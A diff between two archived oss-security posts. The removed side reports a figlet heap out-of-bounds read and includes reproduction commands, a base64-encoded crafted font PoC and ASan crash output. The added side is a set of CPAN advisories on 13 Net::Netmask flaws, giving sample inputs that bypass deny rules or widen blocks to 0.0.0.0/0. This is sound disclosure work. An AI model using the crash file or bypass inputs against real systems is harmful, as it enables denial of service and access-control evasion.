@@ -1,134 +1,651 @@
 X-Archive-Source: openwall-scrape
-X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/24/14
-Message-ID: <CAM4BEOqo0jyX7gHKHjfys8GAhh_nxTSZe-xH_ROetWwMKkSd+g@mail.gmail.com>
-Date: Thu, 24 Dec 2026 15:24:50 +0300
-From: Baran Teyin <baranteyinn@...il.com>
+X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/24/19
+Message-ID: <086332aa-b777-4aff-8d2e-cfb84b906e91@cpansec.org>
+Date: Thu, 24 Dec 2026 20:35:45 +0000
+From: Robert Rothenberg <rrwo@...nsec.org>
 To: oss-security@...ts.openwall.com
-Subject: figlet 2.2.5: heap out-of-bounds read in addchar() via crafted FIGfont (.flf) [CVE request]
+Subject: Net-Netmask for Perl (13 CVEs)
 Content-Type: text/plain; charset=utf-8
 
-Hi,
+CVE-2021-4483
+   Net::Netmask versions before 2.0000 for Perl accept IPv4 octets that
+   are not decimal numbers in match, findNetblock and range2cidrlist
 
-I would like to report a heap-based out-of-bounds read in figlet and
-request a CVE. Upstream (github.com/cmatsuoka/figlet) appears
-unmaintained (no commits in ~6 years), so I am disclosing here.
+CVE-2026-157853
+   Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+   malformed IPv6 addresses and match them against network blocks
 
-Product : figlet 2.2.5 (latest release; also current master)
-          Debian src:figlet 2.2.5-3 / 2.2.5-3.1 (bookworm/trixie/sid)
-Type    : heap-buffer-overflow, out-of-bounds read (CWE-125)
-Impact  : crash / denial of service when rendering text with an
-          attacker-supplied FIGfont. Reachable via `figlet -f <font>`
-          and front-ends sharing the format (e.g. toilet) or that let
-          users supply/select fonts.
+CVE-2026-157854
+   Net::Netmask versions from 1.9104 before 3.000 for Perl report IPv4
+   addresses as contained in IPv6 blocks, and the reverse, because
+   contains does not compare the address family
 
-Root cause
+CVE-2026-157855
+   Net::Netmask versions from 1.9104 before 3.000 for Perl report
+   uppercase IPv6 addresses as outside a block in contains, allowing a
+   deny rule to be bypassed
+
+CVE-2026-157856
+   Net::Netmask versions from 1.9104 before 3.000 for Perl convert IPv6
+   addresses with a dotted-quad tail to a different address, so match
+   and findNetblock give wrong results
+
+CVE-2026-158683
+   Net::Netmask versions from 2.0001 before 3.000 for Perl remove the
+   0.0.0.0/0 entry from a block table when deleteNetblock is called on
+   an invalid block
+
+CVE-2026-158684
+   Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+   when enumerate is called on an invalid block
+
+CVE-2026-158685
+   Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+   malformed IPv6 addresses in range2cidrlist and return blocks that
+   cover unintended addresses
+
+CVE-2026-158686
+   Net::Netmask versions from 1.9104 before 3.000 for Perl report stored
+   IPv6 blocks as absent in checkNetblock, so a deny list check never
+   matches them
+
+CVE-2026-158687
+   Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+   because checkNetblock adds a table entry for each block it does not
+   find
+
+CVE-2026-158688
+   Net::Netmask versions before 3.000 for Perl create 0.0.0.0/0 from a
+   malformed hexadecimal netmask
+
+CVE-2026-158689
+   Net::Netmask versions before 3.000 for Perl accept addresses and
+   network blocks with a trailing newline
+
+CVE-2026-158691
+   Net::Netmask versions before 3.000 for Perl accept IPv4 addresses
+   with trailing dots in match, findNetblock and range2cidrlist
+
+
+========================================================================
+CVE-2021-4483                                        CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2021-4483
+
+   Distribution:  Net-Netmask
+       Versions:  before 2.0000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 2.0000 for Perl accept IPv4 octets that
+are not decimal numbers in match, findNetblock and range2cidrlist
+
+Description
+-----------
+Net::Netmask versions before 2.0000 for Perl accept IPv4 octets that
+are not decimal numbers in match, findNetblock and range2cidrlist.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+Each dot-separated field only has to end in a digit and is converted as
+a Perl number, so "1e1", " 10" and "+10" all become octet 10, and
+10.0.0.0/8 matches "1e1.0.0.1". The constructors reject the same text.
+CVE-2021-29424 covers leading zeros in the same fields.
+
+An application that range-checks a string with these functions and then
+uses that string accepts text that is not an IPv4 address.
+
+Problem types
+-------------
+- CWE-1286 Improper Validation of Syntactic Correctness of Input
+
+Solutions
+---------
+Upgrade to Net-Netmask 2.0000 or later.
+
+References
 ----------
-Each glyph row is allocated to its own trimmed length:
-  figlet.c:1166  thechar[row] = myalloc(sizeof(outchr)*(STRLEN(outline)+1));
-but the smush amount is derived from the first row / overall glyph width
-  figlet.c:1335  currcharwidth = STRLEN(currchar[0]);
-and applied per row in addchar():
-  figlet.c:1530  STRCAT(outputline[row], currchar[row]+smushamount);
-  figlet.c:1518  (right-to-left path)
-A font whose glyph rows have unequal lengths makes
-`currchar[row]+smushamount` point outside the small per-row buffer, so
-strcat() reads out of bounds.
+https://metacpan.org/release/JMASLAK/Net-Netmask-2.0000/changes
+https://www.cve.org/CVERecord?id=CVE-2021-29424
 
-Impact / severity
------------------
-Out-of-bounds read -> crash (denial of service) when a victim renders
-text with a malicious font. Attack vector: a crafted .flf processed by
-figlet or a service/front-end that accepts user-supplied fonts.
 
-Reproduction
-------------
-  git clone https://github.com/cmatsuoka/figlet && cd figlet
-  clang -g -O1 -fsanitize=address \
-    -DDEFAULTFONTDIR='"/usr/share/figlet"' \
-    -DDEFAULTFONTFILE='"standard.flf"' \
-    figlet.c inflate.c zipio.c crc.c utf8.c -o figlet-asan
-  base64 -d > poc.flf <<'EOF'
-<<< ZmxmMmEkIDQgMyAxNCAwIDEwIDAgMTk2C1JtU2xrC0luLTELZWlnbGV0IHJlbGVhc2UgMi4xIC0t
-IDEyIEF1ZyAxOTkzC1Blcm1pc3Npb24gaXMgaGVyZWJ5IGdpdmVuIHRvIG1vZGlmeSB0aGlzIGZv
-bnQsIGFzIGxvbmcgYXNlcQtzdXBwb3J0ZWQgYnkgRklHbGV0IGFuZCBGSUdXaW4uICBNYXkgYWxz
-byBiZSBzbGlnaHRseSBtb2RpZmllZCBmb3IgYmV0dGVyIHVzZAtvZiBuZXcgZnVsbC13aWR0aC9r
-ZXJuL3NtdXNoIGFsdGVybmF0aXZlcywgYnV0QWRlZmF1bHQgb3V0cHV0IGlzIE5PVCBjaGFuZ2Vk
-Lg0KCx8kJFMKICQkUwogJCRAUwogIHwkUwogX3wkUwogXykkUwogICAgQFMKICB8ICkkUwogViBW
-JCBTCiAgICAgIFMKICAgICAgQFMKICBTCiAkUwogJFMKICBffCBffCQgIEBTCiAgIHwkIFMKIChf
-LTwkUwogXyBfLyRTCgogXykgLyQgUwogICAvJCAgUwogXy8gXykkUwogICAgICAgQFMKICAgX3wk
-ICAgUwogICBffCBffCRTCiBcX19fX3wkIFMKICAgICAgICAgQEAKICApJFMKIC8kIFMKICAgIFMK
-ICAgIEBTCiAgIC8kUwogIHwkIFMKICB8JCBTCiBcX1wkQFMKIFwgXCQgQAogICAgfCRACiAgICB8
-JEAKICBfLyQgQEAKIFwgXCAvJCBACiBfICAgX3wkQAogXy8gX1wkIEAKICAgICAgICBAQAogICAg
-fCQgIEAKIF9fIF9ffCRACiAgIF98JCAgQAogICAgICAgIEBACiAgICBACiAgICBACiAgKSRACiAv
-JCBAQAogICAgICAgQAogX19fX3wkQAogICAgICAgQAogICAgICAgQEAKICAgIEAKISAgIEAKIF8p
-JEAKICAgIEBACiAgICAvJEAKICAgLyQgQAogXy8kICBACiAgICAgIEBACiAgICBcJCBACiAgKCAg
-fCRACiBcX18vJCBACiAgICAgICBAQAogXyB8JEAKICAgfCRACiAgX3wkQAogICAgIEBACiBfICAp
-JEAKICAgLyQgQAogX19ffCRACiAgICAgIEBACiBfXyAvJEAKICBfIFwkQAogX19fLyRACiAgICAg
-IEBACiAgfCB8JCBACiBfXyBffCRACiAgIF98JCBACiAgICAgICBAQAogIF9ffCRACiBfXyBcJEAK
-IF9fXy8kQAogICAgICBAQAogICAvJCAgQAogICBfIFwkQAogXF9fXy8kQAogICAgICAgQEAKIF9f
-ICAvJEAKICAgIC8kIEAKICBfLyQgIEAKICAgIN8gIEBACiAgIF8gKSRACiAgIF8gXCRACiBcX19f
-LyRACiAgICAgICBAQAogAAJfX198JEAKIF9fX198JEAKICAgICAgIEBACiBcIFwkIEAKICA+ID4k
-QAogIF8vJCBAAAAQACAgIEBACiBfXyBcJEAKICAgXy8kQAogIF8pJCBACiAgICAgIEBACiAgIF9f
-IFwkIEAKICAvIF9gIHwkQAogIFxfXyxffCRACiBcX19fXy8kIEBACiAgICBcJCAgQAogICBfIFwk
-IEAKIF8vICBfXCRACiAgICAgICAgQEAKICB8JCBACiBfX198JEAKICAgICAgQEAKICAgICB8JEAK
-ICBcICB8JEAKIFxfXy8kIEAKICAgICAgIEBACiAgfCAgLyRACiAgLiA8JCBACiBffFxfXCRACiAg
-ICAgICBAQAogIHwkICAgQAogIHwkICAgQAogX19fX3wkQAogICAgICAgQEAKICAgXCAgfCRACiAg
-fFwvIHwkQAogX3wgIF98JEAKICAgICAgICBAQAogICBcIHwkQAogIC4gIHwkQAogX3xcX3wkQAog
-ICAgICAgQEAKICAgXyBcJCBACiAgKCAgIHwkQAogXF9fXy8kIEAKICAgICAgICBAQAogIF8gXCRA
-CiAgX18vJEAKIF98JCAgQAogICAgICBAQAogICBfIFwkIEAKICAoICAgfCRACiBcX19cX1wkQAog
-ICAgICAgIEBcCiAgXyBcJEAKICAgIC8kQAogX3xfXCRACiAgICAgIEBACiAgIF9ffCRACiBcX18g
-XCRACiBfX19fLyRACiAgICAgICBAQAogX18gX198JEAKICAgICAgfHwkICBACiAgIF98JCAgQAog
-ICAgICAgIEBACiAgfCAgfCRACiAgfCAgfCRACiBcX18vJCBACiAgICAgICBAQAogXCBcICAgLyRA
-CiAgXCBcIC8kIEAKICAgXF8vJCAgQAogICAgICAgICBAQAogXCBcICAgICAgLyRACiAgXCBcIFwg
-IC8kIEAKICAgXF8vXF8vJCAgQAogICAgICAgICAgBABAQAogXCBcICAvJEAKICA+ICA8JCBACiAg
-Xy9cX1wkQGQAICAgICAgIEBACiBcIFwgIC8kQAogIFwgIC8kIEAKICAgX3wkICBACiAgICAgICAg
-QEAKIF9fICAvJEAKICAgIC8kIEAKIF9fX198JEAKICAgICAgIEBACiAgX3wkQAogIHwkIEAKICB8
-JCBACiBfX3wkQEAKIFwgXCQgIEAKICBcIFwkIEAKICAgXF9cJEAKICAgICAgIEBACiBfIHwkQAog
-ICB8JEAgXy8kfCRACiBfX3wkQEAKICBcJCBACiAvXHwkQAogICAgIEAKICAgICBAQAogICAgICAg
-QAogICAgICAgQAogICAgICAgQAogX19fX3wkQEAKICApJEAKIFx8JEAKICAgIEAKICAgIEBACiAg
-ICAgICAgQAogICBfYCB8JEAKLyRACiAgX1xfXCRACiAgICAgICAgXF9fQUFBQUFBQUFBQUFBQUFB
-QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
-QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
-QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
-QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
-QUFBQUFBQUFBQUFBLF98JEAKICAgICAgICBAQAogIHwkICAgQAogICBfIFwkQAogXy5fAAAAAAog
-ICAgICAgQEAKICAgICAgQAogICBffCRACiBcX198JEAKICAgICAgQEAKICAgICAgfCRACiAgIF9g
-IHwkQAogXF9fLF98JEAKICAgICAgICBAQAogICAgICAgQAogICAtXykkQAogXF9fX3wkQAogICAg
-ICAgQEAKICAgX3wkQAogICBffCRACiBffCQgIEAKICAgICAgQEAKICAgICAgICBACiAgIF9gIHwk
-QAogXF9fLCB9JEAKIF9fX18vJCBAQAogIHwkICAgQAogICAgXCQgQAogX3wgX3wkQAogICAgICAg
-QEAKIF8pJEAKICB8JEAKIF99JEAKICAgIEBACiAgIF8pJEAKICAgIHwkQAogICAgfCRACiBfXy8k
-IEBACiAgfCQgIEAKICB8IC8kQAogX1xfXCRACiAgICAgIEBACiAgfCRACiAgfCRACiBffCRACiAg
-ICBAQAogICAgICAgIEAKICAgYCBcJCBACiBffF98X3wkQAogICBffCRACiAgIHwkIEAKIF9fX3wk
-ICAgICBAQAogICAgICAgQAogICAgXCQgQAogX3wgX3wkQAogICAgICAgQEAKICAgICAgIEAKICAg
-XyBcJEAKIFxfX18vJEAKICAgICAgIEBACiAgICAgICBACiAgIF8gXCRACiAgLl9fLyRACiBffCQg
-ICBAQAogICAgICAgIEAKICAgX2AgfCRAFyBcX18sIHwkQAogICAgIF98JEBACiAgICAgIEAKICAg
-X3wkQAogX3wkICBACiAgICAgIEBACiAgICAgIEAKIChfLTwkX3wkQEAKIF9fXy8kQAogICAgICBA
-QAogIHwkICBACiAgIF98JEAKIFxfX3wkQAogICAgICBAQAogICAgICAgQAogIHwgIHwkQAogXF8s
-X3wkQAogICAgICAgQEAKICAgICAgIEAKIFwgXCAvJEAKICBcXy8kIEAKICAgICAgIEBACiAgICAg
-ICAgICBACiBcIFwgIFwgLyRACiAgXF8vXF8vJCBACiAgICAgICAgICBAQAogICAgICAgQAogXCBc
-IC8kQAogIF9cX1wkQAogICAgICAgQEAKICAgICAgIEAKICB8ICB8JEAKIFxfLCB8JEAKIF9fXy8k
-IEBACiAgICAgIEAKIF8gIC8kQAogX19ffCRACiAgICAgIEBACiAgICAvJEAKIF8gfCQgQAogICB8
-JCBACiAgXF9cJEBACiAgfCRACiAgfCRACiAgfCRACiBffCRAQAogXCBcJCAgQAogICAgfF8kQAog
-ICAgfCQgQAogCiAgICAgQEAKICBcIHwkQAogL1wvJCBACiAgICAgIEAKICAgICAgQEAKIF8pIFxf
-KSRACiAgIF8gXCQgQAogIC8gIF9cJEAKICAgICAgICAAAIB/XykgIF8pJEAKICAgX18gXCRACiBc
-X19fXy8kQAogICAgICAgIEBACiBfKSBfKSRACiAgfCAgfCRACiBcX18vJCBACiAgICAgICBAQAog
-XykgIF8pJEAKICAgX2AgfCRACiBcX18sX3wkQAogICAgICAgIGNACiBfKSBfKSRACiAgIF8gXCRA
-CiBcX19fLyRACiAgICAgICBAQAogXykgXykkQAogIHwgIHwkQAogXF8sX3wkQAogICAgICAgQEAK
-ICAgXyBcJEAKICB8PCA8JEAKICB8X0EvJEAKIF98JCAgIEBACjE2MCAgTk8= >>>
-EOF
-  ./figlet-asan -f poc.flf test
+========================================================================
+CVE-2026-157853                                      CPAN Security Group
+========================================================================
 
-ASan output (abridged)
-----------------------
-  ERROR: AddressSanitizer: heap-buffer-overflow READ of size 1
-    #0 strcat
-    #1 addchar figlet.c:1530
-  1 bytes before 8-byte region allocated by:
-    myalloc figlet.c:292 <- readfontchar figlet.c:1166
+         CVE ID:  CVE-2026-157853
 
-I would like to request a CVE for this issue. Happy to provide more
-detail.
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
 
-Regards,
-Baran Teyin
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+malformed IPv6 addresses and match them against network blocks
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+malformed IPv6 addresses and match them against network blocks.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The constructors accept any run of hexadecimal digits and colons that
+contains two colons. An address with fewer than eight groups and no
+"::" is padded with zero groups, so safe_new returns 2001:db8:1::/128
+for "2001:db8:1". match and findNetblock do not validate the address
+and read each group up to its first character that is not a hexadecimal
+digit, so "2001:db8:1::1 any text" matches as 2001:db8:1::1.
+
+An application that validates or range-checks an address from an
+untrusted source with the module accepts text that is not an IPv6
+address.
+
+Problem types
+-------------
+- CWE-1286 Improper Validation of Syntactic Correctness of Input
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+Credits
+-------
+Jorge Cordova Pelayo, finder
+
+
+========================================================================
+CVE-2026-157854                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-157854
+
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl report IPv4
+addresses as contained in IPv6 blocks, and the reverse, because
+contains does not compare the address family
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl report IPv4
+addresses as contained in IPv6 blocks, and the reverse, because
+contains does not compare the address family.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The base address and prefix length of the two blocks are compared as
+integers. The IPv6 block ::/0 contains every IPv4 address, and
+10.0.0.0/8 contains the IPv6 address ::a00:1. match returns false
+across address families.
+
+An access list that tests peers with contains admits every IPv4 peer
+once it holds a rule for all of IPv6, such as any6 or ::/0.
+
+Problem types
+-------------
+- CWE-1023 Incomplete Comparison with Missing Factors
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-157855                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-157855
+
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl report
+uppercase IPv6 addresses as outside a block in contains, allowing a
+deny rule to be bypassed
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl report
+uppercase IPv6 addresses as outside a block in contains, allowing a
+deny rule to be bypassed.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The constructor accepts only lowercase hexadecimal digits in an IPv6
+address. contains builds a block from a string argument with the
+constructor and does not check the result for an error, so an address
+the constructor cannot parse is reported as not contained. For
+2001:db8::/32, contains is true for 2001:db8::1 and false for
+2001:DB8::1, the same address. match accepts both.
+
+An attacker who controls the text of an address can pass a deny rule
+tested with contains by writing the address in uppercase.
+
+Problem types
+-------------
+- CWE-178 Improper Handling of Case Sensitivity
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-157856                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-157856
+
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl convert IPv6
+addresses with a dotted-quad tail to a different address, so match and
+findNetblock give wrong results
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl convert IPv6
+addresses with a dotted-quad tail to a different address, so match and
+findNetblock give wrong results.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The pattern that splits off the dotted quad leaves all but the last
+digit of its first octet attached to the preceding group. Those digits
+are read as hexadecimal and the group grows to five or six digits,
+which shifts the groups before it left by 4 or 8 bits. Only an address
+with a one-digit first octet is converted correctly. findOuterNetblock,
+findAllNetblock and range2cidrlist use the same conversion.
+
+A rule for ::ffff:0:0/96 does not match ::ffff:203.0.113.7, the form in
+which a dual-stack socket reports an IPv4 peer. An address outside a
+block can also match it.
+
+Problem types
+-------------
+- CWE-185 Incorrect Regular Expression
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158683                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158683
+
+   Distribution:  Net-Netmask
+       Versions:  from 2.0001 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 2.0001 before 3.000 for Perl remove the
+0.0.0.0/0 entry from a block table when deleteNetblock is called on an
+invalid block
+
+Description
+-----------
+Net::Netmask versions from 2.0001 before 3.000 for Perl remove the
+0.0.0.0/0 entry from a block table when deleteNetblock is called on an
+invalid block.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+new returns an object for input it cannot parse and records the error
+in it. That object has the base address and prefix length of 0.0.0.0/0,
+and deleteNetblock does not check for the error. safe_new and new2
+return undef for the same input.
+
+Untrusted text passed through new to deleteNetblock deletes a stored
+0.0.0.0/0 block. Lookups that matched only that block then find
+nothing.
+
+Problem types
+-------------
+- CWE-754 Improper Check for Unusual or Exceptional Conditions
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158684                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158684
+
+   Distribution:  Net-Netmask
+       Versions:  before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+when enumerate is called on an invalid block
+
+Description
+-----------
+Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+when enumerate is called on an invalid block.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+new returns an object for input it cannot parse and records the error
+in it. That object has a prefix length of 0. enumerate does not check
+for the error and builds a list of 2**32 addresses. safe_new and new2
+return undef for the same input.
+
+An application that builds a block from untrusted text with new and
+enumerates it runs out of memory.
+
+Problem types
+-------------
+- CWE-754 Improper Check for Unusual or Exceptional Conditions
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158685                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158685
+
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+malformed IPv6 addresses in range2cidrlist and return blocks that cover
+unintended addresses
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl accept
+malformed IPv6 addresses in range2cidrlist and return blocks that cover
+unintended addresses.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The endpoints are not validated. An IPv6 endpoint with fewer than eight
+groups and no "::" is padded with zero groups, so
+range2cidrlist('1:2:3', '1:2:4') returns 1:2:3::/48 and 1:2:4::/128.
+
+An access list built from untrusted range endpoints matches addresses
+the endpoints did not name.
+
+Problem types
+-------------
+- CWE-1286 Improper Validation of Syntactic Correctness of Input
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158686                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158686
+
+   Distribution:  Net-Netmask
+       Versions:  from 1.9104 before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions from 1.9104 before 3.000 for Perl report stored
+IPv6 blocks as absent in checkNetblock, so a deny list check never
+matches them
+
+Description
+-----------
+Net::Netmask versions from 1.9104 before 3.000 for Perl report stored
+IPv6 blocks as absent in checkNetblock, so a deny list check never
+matches them.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+storeNetblock stores an IPv6 block under its base address with a "0"
+prefix. checkNetblock looks the block up without the prefix and returns
+false for every IPv6 block. findNetblock uses the prefix and finds the
+same block.
+
+A deny list tested with checkNetblock lets every listed IPv6 block
+through.
+
+Problem types
+-------------
+- CWE-1025 Comparison Using Wrong Factors
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158687                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158687
+
+   Distribution:  Net-Netmask
+       Versions:  before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+because checkNetblock adds a table entry for each block it does not
+find
+
+Description
+-----------
+Net::Netmask versions before 3.000 for Perl allow memory exhaustion
+because checkNetblock adds a table entry for each block it does not
+find.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+Looking up a block with a base address that is not in the table creates
+an empty entry for that address. Nothing removes these entries.
+
+An attacker who can cause lookups of many distinct blocks grows the
+table until memory runs out.
+
+Problem types
+-------------
+- CWE-770 Allocation of Resources Without Limits or Throttling
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158688                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158688
+
+   Distribution:  Net-Netmask
+       Versions:  before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 3.000 for Perl create 0.0.0.0/0 from a
+malformed hexadecimal netmask
+
+Description
+-----------
+Net::Netmask versions before 3.000 for Perl create 0.0.0.0/0 from a
+malformed hexadecimal netmask.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+A netmask passed as a separate argument is treated as hexadecimal when
+"0x" and a hexadecimal digit appear anywhere in it. The whole string is
+then converted, and a string that does not start with a hexadecimal
+number converts to 0, the netmask of 0.0.0.0/0. safe_new('10.1.2.3',
+'x0xffffff00') returns 0.0.0.0/0 without an error.
+
+A rule built from such a netmask covers every IPv4 address.
+
+Problem types
+-------------
+- CWE-777 Regular Expression without Anchors
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158689                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158689
+
+   Distribution:  Net-Netmask
+       Versions:  before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 3.000 for Perl accept addresses and
+network blocks with a trailing newline
+
+Description
+-----------
+Net::Netmask versions before 3.000 for Perl accept addresses and
+network blocks with a trailing newline.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The patterns that validate input end in "$", which also matches before
+a newline at the end of the string. safe_new("10.0.0.0/8\n") returns
+10.0.0.0/8 and match("10.0.0.1\n") is true. Text on a further line is
+rejected.
+
+An application that validates a string with the module and then uses
+that string keeps the newline.
+
+Problem types
+-------------
+- CWE-185 Incorrect Regular Expression
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
+
+
+========================================================================
+CVE-2026-158691                                      CPAN Security Group
+========================================================================
+
+         CVE ID:  CVE-2026-158691
+
+   Distribution:  Net-Netmask
+       Versions:  before 3.000
+       MetaCPAN:  https://metacpan.org/dist/Net-Netmask
+       VCS Repo:  https://github.com/jmaslak/Net-Netmask
+
+
+Net::Netmask versions before 3.000 for Perl accept IPv4 addresses with
+trailing dots in match, findNetblock and range2cidrlist
+
+Description
+-----------
+Net::Netmask versions before 3.000 for Perl accept IPv4 addresses with
+trailing dots in match, findNetblock and range2cidrlist.
+
+Net::Netmask parses, manipulates and looks up IP network blocks.
+
+The address is split on dots and trailing empty fields are dropped, so
+"10.0.0.1." and "10.0.0.1...." are read as 10.0.0.1. The constructors
+reject the same text.
+
+An application that range-checks a string with these functions and then
+uses that string accepts text that is not an IPv4 address.
+
+Problem types
+-------------
+- CWE-1286 Improper Validation of Syntactic Correctness of Input
+
+Solutions
+---------
+Upgrade to Net-Netmask 3.000 or later.
+
+References
+----------
+https://metacpan.org/release/JMASLAK/Net-Netmask-3.000/changes
 
